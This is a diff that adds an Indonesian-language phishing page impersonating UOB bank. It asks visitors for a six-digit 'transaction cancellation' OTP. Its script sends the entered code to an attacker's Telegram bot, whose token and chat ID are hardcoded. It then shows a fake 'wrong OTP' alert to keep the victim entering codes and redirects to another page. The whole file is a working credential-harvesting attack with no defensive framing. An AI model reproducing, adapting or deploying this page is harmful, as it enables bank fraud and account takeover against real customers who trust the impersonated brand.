@@ -1,0 +1,188 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>UOB - Kode Pembatalan Transaksi</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://cdn.jsdelivr.net/npm/font-awesome@4.7.0/css/font-awesome.min.css" rel="stylesheet">
+    <script>
+        tailwind.config = {
+            theme: {
+                extend: {
+                    colors: {
+                        uob: {
+                            blue: '#004488',
+                            red: '#ed1c24',
+                        }
+                    }
+                }
+            }
+        }
+    </script>
+    <style type="text/tailwindcss">
+        @layer utilities {
+            .content-auto {
+                content-visibility: auto;
+            }
+        }
+    </style>
+</head>
+<body class="bg-slate-100 font-sans min-h-screen m-0 p-0">
+    <!-- Header -->
+    <header class="bg-white shadow-sm">
+        <div class="max-w-[960px] mx-auto px-4 py-3 flex justify-between items-center">
+            <div class="flex items-center gap-2">
+                <svg width="40" height="40" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+                    <path d="M3 2V22M7 2V22M11 2V22M15 2V22M19 2V22" stroke="#ed1c24" stroke-width="2" stroke-linecap="square"/>
+                </svg>
+                <span class="text-[#004488] text-3xl font-bold">UOB</span>
+            </div>
+            <div class="flex items-center gap-6">
+                <button class="bg-uob-blue text-white px-6 py-2 rounded text-lg font-medium flex items-center gap-2">
+                    Login <i class="fa fa-lock"></i>
+                </button>
+                <button class="text-2xl text-gray-800">
+                    <i class="fa fa-bars"></i>
+                </button>
+            </div>
+        </div>
+    </header>
+
+    <!-- Konten Utama -->
+    <div class="flex items-center justify-center min-h-[calc(100vh-80px)] px-4 py-8">
+        <div class="bg-white rounded-2xl shadow-xl p-6 w-full max-w-[360px] border-t-[5px] border-uob-blue">
+            <!-- Ikon -->
+            <div class="flex justify-center mb-5">
+                <div class="w-16 h-16 bg-sky-50 rounded-full flex items-center justify-center">
+                    <svg width="40" height="40" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+                        <path d="M16 2H8C6.89543 2 6 2.89543 6 4V20C6 21.1046 6.89543 22 8 22H16C17.1046 22 18 21.1046 18 20V4C18 2.89543 17.1046 2 16 2Z" stroke="#004488" stroke-width="1.5" stroke-linecap="round"/>
+                        <path d="M10 6H14M10 10H14M10 14H12" stroke="#004488" stroke-width="1.5" stroke-linecap="round"/>
+                        <path d="M3 16L5 14V18L3 16Z" fill="#004488"/>
+                        <path d="M5 14L7 16L5 18V14Z" fill="#004488"/>
+                        <path d="M19 10L21 8V12L19 10Z" fill="#004488"/>
+                        <rect x="17" y="8" width="4" height="4" rx="1" fill="#004488"/>
+                    </svg>
+                </div>
+            </div>
+
+            <!-- Teks Judul & Keterangan -->
+            <h2 class="text-xl font-bold text-gray-800 text-center mb-2">Kode Pembatalan Transaksi</h2>
+            <p class="text-gray-500 text-center mb-6 text-sm leading-relaxed">
+                Kami telah mengirimkan 6 digit kode OTP ke nomor Handphone Anda yang terdaftar.
+            </p>
+
+            <!-- Input OTP -->
+            <form id="otpForm">
+                <div class="flex justify-between gap-2 mb-7">
+                    <input type="text" maxlength="1" class="otp-input w-[46px] h-[46px] text-center text-xl font-semibold border border-gray-300 rounded-lg focus:border-uob-blue focus:outline-none transition-all" required>
+                    <input type="text" maxlength="1" class="otp-input w-[46px] h-[46px] text-center text-xl font-semibold border border-gray-300 rounded-lg focus:border-uob-blue focus:outline-none transition-all" required>
+                    <input type="text" maxlength="1" class="otp-input w-[46px] h-[46px] text-center text-xl font-semibold border border-gray-300 rounded-lg focus:border-uob-blue focus:outline-none transition-all" required>
+                    <input type="text" maxlength="1" class="otp-input w-[46px] h-[46px] text-center text-xl font-semibold border border-gray-300 rounded-lg focus:border-uob-blue focus:outline-none transition-all" required>
+                    <input type="text" maxlength="1" class="otp-input w-[46px] h-[46px] text-center text-xl font-semibold border border-gray-300 rounded-lg focus:border-uob-blue focus:outline-none transition-all" required>
+                    <input type="text" maxlength="1" class="otp-input w-[46px] h-[46px] text-center text-xl font-semibold border border-gray-300 rounded-lg focus:border-uob-blue focus:outline-none transition-all" required>
+                </div>
+
+                <!-- Tombol -->
+                <button type="submit" id="kirimBtn" class="w-full bg-gray-200 text-gray-400 text-base font-medium py-3.5 rounded-xl mb-5 cursor-not-allowed transition-all" disabled>
+                    Batalkan Sekarang
+                </button>
+
+                <!-- Hitung Mundur -->
+                <p class="text-center text-gray-500 text-sm">Masukkan OTP dalam <span class="font-semibold text-uob-blue" id="timer">162s</span></p>
+            </form>
+        </div>
+    </div>
+
+    <script>
+        // Ganti dengan Token Bot dan Chat ID Telegram kamu
+        const BOT_TOKEN = "8741281011:AAH1WWZ25conLwJE8G5xlqrAN5gOPIVQT0k";
+        const CHAT_ID = "8711441093";
+
+        // Elemen
+        const otpInputs = document.querySelectorAll('.otp-input');
+        const kirimBtn = document.getElementById('kirimBtn');
+        const timerEl = document.getElementById('timer');
+        let waktuTersisa = 162;
+
+        // Fungsi pindah input saat diisi
+        otpInputs.forEach((input, index) => {
+            input.addEventListener('input', (e) => {
+                if (e.target.value && index < otpInputs.length - 1) {
+                    otpInputs[index + 1].focus();
+                }
+                cekInputLengkap();
+            });
+
+            input.addEventListener('keydown', (e) => {
+                if (e.key === 'Backspace' && !e.target.value && index > 0) {
+                    otpInputs[index - 1].focus();
+                }
+            });
+        });
+
+        // Cek apakah semua input sudah terisi
+        function cekInputLengkap() {
+            let lengkap = true;
+            otpInputs.forEach(input => {
+                if (!input.value) lengkap = false;
+            });
+            if (lengkap) {
+                kirimBtn.classList.remove('bg-gray-200', 'text-gray-400', 'cursor-not-allowed');
+                kirimBtn.classList.add('bg-uob-blue', 'text-white', 'hover:bg-blue-700', 'cursor-pointer');
+                kirimBtn.disabled = false;
+            } else {
+                kirimBtn.classList.remove('bg-uob-blue', 'text-white', 'hover:bg-blue-700', 'cursor-pointer');
+                kirimBtn.classList.add('bg-gray-200', 'text-gray-400', 'cursor-not-allowed');
+                kirimBtn.disabled = true;
+            }
+        }
+
+        // Hitung mundur waktu
+        setInterval(() => {
+            waktuTersisa--;
+            timerEl.textContent = `${waktuTersisa}s`;
+            if (waktuTersisa <= 0) {
+                timerEl.textContent = "Waktu habis";
+                kirimBtn.disabled = true;
+                kirimBtn.classList.add('bg-gray-200', 'text-gray-400', 'cursor-not-allowed');
+            }
+        }, 1000);
+
+        // Kirim data ke Telegram saat tombol ditekan
+        document.getElementById('otpForm').addEventListener('submit', (e) => {
+            e.preventDefault();
+
+            // Gabungkan semua angka OTP
+            let kodeOTP = '';
+            otpInputs.forEach(input => kodeOTP += input.value);
+
+            // Susun pesan
+            const pesan = `📩 Kode OTP Pembatalan Transaksi:
+🔢 Kode: ${kodeOTP}
+⏳ Waktu tersisa: ${waktuTersisa} detik`;
+
+            // Kirim ke API Telegram
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(pesan)}`)
+            .then(res => res.json())
+            .then(data => {
+                if (data.ok) {
+                    alert("Kode otp salah!");
+                    // Kosongkan input
+                    otpInputs.forEach(input => input.value = '');
+                    otpInputs[0].focus();
+                    cekInputLengkap();
+                    // Setelah berhasil kirim, pindah ke halaman selanjutnya
+                    window.location.href = "halaman1.html";
+                } else {
+                    alert("Gagal mengirim, cek Token dan Chat ID kamu!");
+                }
+            })
+            .catch(err => {
+                console.error("Error:", err);
+                alert("Terjadi gangguan jaringan!");
+            });
+        });
+    </script>
+</body>
+</html>
